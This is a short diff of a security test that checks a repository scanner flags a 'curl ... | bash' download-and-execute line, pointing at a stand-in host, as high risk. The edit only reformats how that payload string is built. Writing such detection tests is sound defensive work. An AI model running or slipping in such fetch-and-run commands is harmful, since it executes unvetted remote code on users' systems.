@@ -12,7 +12,11 @@ class RepositorySecurityTests(unittest.TestCase):
     def test_detects_download_pipe_shell(self):
         with tempfile.TemporaryDirectory() as directory:
             path = Path(directory) / "install.sh"
-            payload = "curl " + "https://example.invalid/install.sh" + " | bash\n"
+            payload = (
+                "curl "
+                + "https://example.invalid/install.sh"
+                + " | bash\n"
+            )
             path.write_text(payload, encoding="utf-8")
             report = scan_repository(directory)
             self.assertEqual(report["verdict"], "high_risk")
